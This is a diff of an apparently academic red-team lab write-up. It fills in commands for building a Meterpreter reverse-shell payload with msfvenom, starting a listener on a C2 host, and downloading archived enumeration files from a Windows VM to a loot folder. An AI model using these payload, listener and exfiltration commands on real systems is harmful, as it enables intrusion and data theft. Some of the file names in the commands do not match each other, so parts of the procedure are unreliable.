@@ -183,28 +183,28 @@ Compress all Task 1 output files into one archive using each tool below, with a 
 ```powershell
 tar -czvf C:\temp\enum_stage2.tar.gz -C C:\temp\ 01_user_groups_privileges.txt 02_running_processes.txt 03_network_connections.txt 04_running_services.txt 05_local_users.txt 06_local_groups.txt 07_administrators.txt 08_network_configuration.txt 09_firewall_policies.txt 10_arp_table.txt 11_smb_sessions.txt 12_system_information.txt
 ```
-<img width="XXX" height="XXX" alt="tar archive creation" src="" />
+<img width="1040" height="233" alt="image" src="https://github.com/user-attachments/assets/61e2386e-55b9-4220-933a-aeb15ae20182" />
 
 **PowerShell Compress-Archive**
 
 ```powershell
 Compress-Archive -Path C:\temp\*.txt -DestinationPath C:\temp\enum_stage3.zip
 ```
-<img width="XXX" height="XXX" alt="Compress-Archive output" src="" />
+<img width="730" height="37" alt="image" src="https://github.com/user-attachments/assets/baef1428-7374-4e87-9059-944b0a298aac" />
 
 **makecab**
 
 ```powershell
 makecab /D CabinetName1=enum_stage4.cab /D DiskDirectoryTemplate=C:\temp\ C:\temp\01_user_groups_privileges.txt C:\temp\enum_stage4.cab
 ```
-<img width="XXX" height="XXX" alt="makecab output" src="" />
+<img width="1034" height="91" alt="image" src="https://github.com/user-attachments/assets/7b7b7afe-669d-4fe0-a08a-64505e323b7a" />
 
 Confirm all four archives exist in `C:\temp\`.
 
 ```powershell
-dir C:\temp\*.7z, C:\temp\*.tar, C:\temp\*.zip, C:\temp\*.cab
+dir C:\temp\*.7z, C:\temp\*.tar.gz, C:\temp\*.zip, C:\temp\*.cab
 ```
-<img width="XXX" height="XXX" alt="all four archives listed" src="" />
+<img width="699" height="230" alt="image" src="https://github.com/user-attachments/assets/9f89f375-b2a3-44ec-bd06-20a463d4fd2b" />
 
 ---
 
@@ -215,39 +215,44 @@ dir C:\temp\*.7z, C:\temp\*.tar, C:\temp\*.zip, C:\temp\*.cab
 Generate a Meterpreter payload for the Windows VM on a non-default port (not 4444).
 
 ```bash
-msfvenom ...
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.37 LPORT=8443 -f exe -o /tmp/payload.exe
 ```
-<img width="XXX" height="XXX" alt="msfvenom payload generation" src="" />
-
+<img width="617" height="214" alt="image" src="https://github.com/user-attachments/assets/05c9ac7c-79ca-4352-84c1-ecddbab6fc64" />
 Start the listener on the Kali/C2 server.
 
 ```bash
 msfconsole -x "..."
+msf6 > use exploit/multi/handler
+msf6 exploit(multi/handler) > set PAYLOAD windows/x64/meterpreter/reverse_tcp
+msf6 exploit(multi/handler) > set LHOST 10.0.17.37
+msf6 exploit(multi/handler) > set LPORT 8443
+msf6 exploit(multi/handler) > exploit -j
 ```
-<img width="XXX" height="XXX" alt="listener started" src="" />
+<img width="321" height="672" alt="image" src="https://github.com/user-attachments/assets/8ef87a02-442a-4d25-9a02-63b1364d7e7c" />
 
 Run the payload on the Windows VM and confirm the Meterpreter session opens.
 
-<img width="XXX" height="XXX" alt="Meterpreter session established" src="" />
+<img width="702" height="64" alt="image" src="https://github.com/user-attachments/assets/8dd25cdb-8702-43b9-a4dc-16d8772237de" />
 
 ### Part B: File Exfiltration (20 pts)
 
 Download each archive from `C:\temp\` to the C2 server using Meterpreter's `download` command.
 
 ```
-meterpreter > download C:\\temp\\archive1.7z /root/loot/
-meterpreter > download C:\\temp\\archive2.tar /root/loot/
-meterpreter > download C:\\temp\\archive3.zip /root/loot/
-meterpreter > download C:\\temp\\archive4.cab /root/loot/
+sessions -i 1
+meterpreter > download C:\\temp\\archive1.7z /home/champuser/loot/
+meterpreter > download C:\\temp\\archive2.tar /home/champuser/loot/
+meterpreter > download C:\\temp\\archive3.zip /home/champuser/loot/
+meterpreter > download C:\\temp\\archive4.cab /home/champuser/loot/
 ```
-<img width="XXX" height="XXX" alt="successful download of each archive" src="" />
+<img width="813" height="222" alt="image" src="https://github.com/user-attachments/assets/ba6dfa16-7ee2-4e90-9665-49086c2fa858" />
 
 Verify each file transferred completely and check sizes on the Kali side.
 
 ```bash
 ls -la /root/loot/
 ```
-<img width="XXX" height="XXX" alt="ls -la showing transferred files with correct sizes" src="" />
+<img width="574" height="224" alt="image" src="https://github.com/user-attachments/assets/ed55223c-bad1-4aff-8c96-7a66a0d0d379" />
 
 ---
 
@@ -256,10 +261,10 @@ ls -la /root/loot/
 Decompress each archive on the Kali/C2 server.
 
 ```bash
-# decompression command for archive 1 (7z)
-# decompression command for archive 2 (tar)
-# decompression command for archive 3 (zip)
-# decompression command for archive 4 (cab)
+7z x /home/champuser/loot/enum_stage1.7z -o/home/champuser/loot/extracted_7z/
+tar -xvf /home/champuser/loot/enum_stage2.tar -C /home/champuser/loot/extracted_tar/
+unzip /home/champuser/loot/enum_stage3.zip -d /home/champuser/loot/extracted_zip/
+cabextract /home/champuser/loot/enum_stage4.cab -d /home/champuser/loot/extracted_cab/
 ```
 <img width="XXX" height="XXX" alt="decompression commands running" src="" />
 
